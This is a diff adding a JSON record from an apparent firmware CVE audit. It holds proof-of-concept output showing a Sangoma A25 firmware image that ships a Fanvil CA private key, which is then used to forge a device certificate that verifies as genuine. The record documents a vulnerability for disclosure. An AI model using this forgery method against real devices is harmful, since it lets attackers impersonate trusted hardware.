@@ -1,0 +1,17 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Sangoma/A-Series_A25_2.10.0.6746__B12-22/image/3.png",
+ "code": "== [0] firmware under test\nc2497b44cd269e9f44ec5dc514e49866355354cac0136e84f45c7325195b0dc1  /home/tangzhizhuo/FirmwareUpdateAudit/downloads/batch_12/sangoma/2_10_0_6746_A25_firmware.z\n\n== [1] unpack the PHON01MIMG container (python -I, stdlib only) and locate the CA bundle\n  inode=vol+0x003b758 data=vol+0x003b77c file=0x03b7e2 size=    9727 rootfs/etc.tar.gz\n--- rootfs/etc.tar.gz: 9727 bytes, first 16 bytes 111108002b1b995a0003ec59c996a3c8\ngunzip (after restoring 1f8b magic) -> 30720 bytes, sha256 f552bdfc9e2702ff9900ee025548c220ab86ac566728cf202fc30bd590396014\n  tar ca/ca.crt                                mode=0o775 size=  1489 sha256=6a8b3a386aa4b68f74b386b59788b328f4e22c25564260003b0bedfbdd7856f3\n  tar ca/ca.key                                mode=0o775 size=  1675 sha256=ff4929998262d0250917b99398c9f1bd82849b83858157ffde7a9fcd0856423a\n  tar defTrustCert/ca.crt                      mode=0o775 size=  2804 sha256=5be8e324c98024259c8e0fce783189a357405cdfb943f4fdfccde1d5ae232baf\n\n== [2] the shipped key is the private half of the shipped CA certificate\nRSA key ok\nsubject=C=CN, ST=Guangdong, L=Shenzhen, O=Fanvil Technology Co., Ltd, CN=Fanvil Equipment Issuing (CA), emailAddress=support@fanvil.com\nissuer=C=CN, ST=Guangdong, L=Shenzhen, O=Fanvil Technology Co., Ltd, CN=Fanvil Equipment Issuing (CA), emailAddress=support@fanvil.com\nnotBefore=Feb  9 06:42:20 2018 GMT\nnotAfter=Feb  9 06:42:20 2038 GMT\nsha256(modulus) of ca.crt public key : 06434ec22ef8e81820e6676c85a43e0805582332f99c55a3b0e1968f50dbbd82\nsha256(modulus) of ca.key private key: 06434ec22ef8e81820e6676c85a43e0805582332f99c55a3b0e1968f50dbbd82\n\n== [3] forge a device certificate signed with the key taken from the firmware\nsubject=C=CN, ST=GuangDong, L=ShenZhen, O=Fanvil Technology Co., Ltd, OU=Device, CN=POC-FORGED-DEVICE\nsubject=C=CN, ST=GuangDong, L=ShenZhen, O=Fanvil Technology Co., Ltd, OU=Device, CN=POC-FORGED-DEVICE\nissuer=C=CN, ST=Guangdong, L=Shenzhen, O=Fanvil Technology Co., Ltd, CN=Fanvil Equipment Issuing (CA), emailAddress=support@fanvil.com\nserial=0102030405\n\n== [4] a relying party that trusts the CA certificate verifies the forged certificate as genuine\nforged_device.pem: OK\nrc=0\n\n== [5] control: a certificate signed by an unrelated key is rejected\nC=CN, ST=GuangDong, L=ShenZhen, O=Fanvil Technology Co., Ltd, OU=Device, CN=POC-FORGED-DEVICE\nerror 20 at 0 depth lookup: unable to get local issuer certificate\nerror control.pem: verification failed\nrc=2\n\n== cleanup: key material extracted from the firmware is removed\nremoved\n",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  9,
+  18,
+  19,
+  28,
+  29,
+  33,
+  34,
+  35
+ ],
+ "title": "poc/forge_device_cert.sh -- real server output (offline; openssl 3.6.5): forge a device certificate with the key taken from the firmware"
+}
